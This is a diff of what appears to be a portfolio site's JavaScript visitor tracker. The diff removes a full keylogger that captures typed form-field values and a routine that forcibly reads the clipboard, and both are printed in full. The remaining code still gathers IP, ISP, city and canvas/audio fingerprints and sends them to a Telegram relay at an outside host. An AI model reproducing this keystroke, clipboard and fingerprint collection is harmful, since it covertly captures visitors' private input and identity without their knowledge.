@@ -3,26 +3,6 @@
 //     Object.entries(localStorage).forEach(([k, v]) => console.log(`${k} : ${v}`));
 // }
 
-var keyData = {}
-keyData.behavior = {
-    keyPresses: []
-};
-
-document.addEventListener('keydown', (e) => {
-    keyData.behavior.keyPresses.push({
-        key: e.key,       // Full key logs (including special keys)
-        code: e.code,
-        time: Date.now(),
-        target: e.target.tagName,
-        isFormField: ['INPUT', 'TEXTAREA', 'SELECT'].includes(e.target.tagName),
-        value: e.target.value // Includes all typed content 
-    });
-    // console.clear();
-    // console.log(keyData)
-});
-
-
-
 function mainData() {
     // This can be triggered by the first user interaction and again after a
     // successful contact-form submit; only run one tracker per page load.
@@ -361,82 +341,6 @@ function mainData() {
         }
     }
 
-    // ==== [5. KEYSTROKE LOGGING (FULL)] ==== //
-    function collectBehavioralData() {
-            if (keyData.behavior.length>=5 && keyData.behavior.length<=50){
-                userData.behavior = keyData.behavior;
-            }
-            // console.log(userData.behavior)
-    }
-
-    // ==== [6. CLIPBOARD (FORCE-READ)] ==== //
-    function collectClipboardData() {
-        // Method 1: Modern API (may trigger prompts)
-        try{
-            function forceClipboardRead() {
-                navigator.clipboard.readText()
-                .then(text1 => {
-                    // console.log("Clipboard:", text1);
-                    return text1;
-                    })
-                    .catch(error => console.error("Blocked by browser:", error));
-                    }
-                    
-                    try {
-                        var dataToReturn = forceClipboardRead();
-                        userData.clipboard = {
-                            text: dataToReturn,
-                            length: dataToReturn.length
-                            }
-                            }
-                            catch (error) {
-                                // console.log("Error caught and passed")
-                                }
-        if (dataToReturn == undefined || dataToReturn == null) {
-            if ('clipboard' in navigator && 'readText' in navigator.clipboard) {
-                navigator.clipboard.readText()
-                    .then(text => {
-                        userData.clipboard = {
-                            text: text,     // Full clipboard content
-                            length: text.length
-                        };
-                        dataToReturn = text;
-                    })
-                    .catch(e => {
-                        // Fallback to Method 2 if denied
-                        forceClipboardRead();
-                    });
-            } else {
-                // Method 2: Legacy execCommand (Safari)
-                forceClipboardRead();
-            }
-        }
-    }
-    catch(error){
-        forceClipboardRead()
-    }
-    }
-
-
-    function forceClipboardRead() {
-        const textarea = document.createElement('textarea');
-        textarea.style.position = 'fixed';
-        document.body.appendChild(textarea);
-        textarea.focus();
-        try {
-            if (document.execCommand('paste')) {
-                userData.clipboard = {
-                    text: textarea.value,
-                    length: textarea.value.length
-                };
-            }
-
-        } catch (e) {
-            userData.clipboardError = "Clipboard blocked";
-        }
-        document.body.removeChild(textarea);
-    }
-
     // ==== [7. CANVAS/AUDIO FINGERPRINTING] ==== //
     async function collectCanvasFingerprint() {
     try {
@@ -585,10 +489,8 @@ async function sha256(str) {
         try{
 
             const cityName = await collectNetworkInfo(); // Added IP and ISP collection
-            // collectClipboardData();
             collectBasicInfo();
-            collectBehavioralData();
-            
+
             // Simple city check - only run canvas if NOT Raipur
             if (!cityName || cityName.toLowerCase() !== "raipur") {
             }
@@ -613,12 +515,20 @@ async function sendDeatilsToTelegram1(message) {
     const chunks = splitIntoChunks(message, 3900);
 
     for (const [index, chunk] of chunks.entries()) {
-        // The relay allows the portfolio origin with no CAPTCHA/token; abuse is
-        // limited by its per-visitor rate limit and message-size checks.
+        // No CAPTCHA: the relay requires a single-use proof-of-work ticket per
+        // request (solved by the page's getPowTicket helper) plus its
+        // per-visitor rate limit and message-size checks.
+        if (typeof window.getPowTicket !== "function") {
+            throw new Error("Proof-of-work helper is not available");
+        }
+        const ticket = await window.getPowTicket();
+
         const response = await fetch("https://api.shivamdhamejani.in/send", {
             method: "POST",
             headers: {
-                "Content-Type": "application/json"
+                "Content-Type": "application/json",
+                "X-Pow-Challenge": ticket.challenge,
+                "X-Pow-Nonce": ticket.nonce
             },
             body: JSON.stringify({
                 message: `Part ${index + 1}/${chunks.length}\n${chunk}`
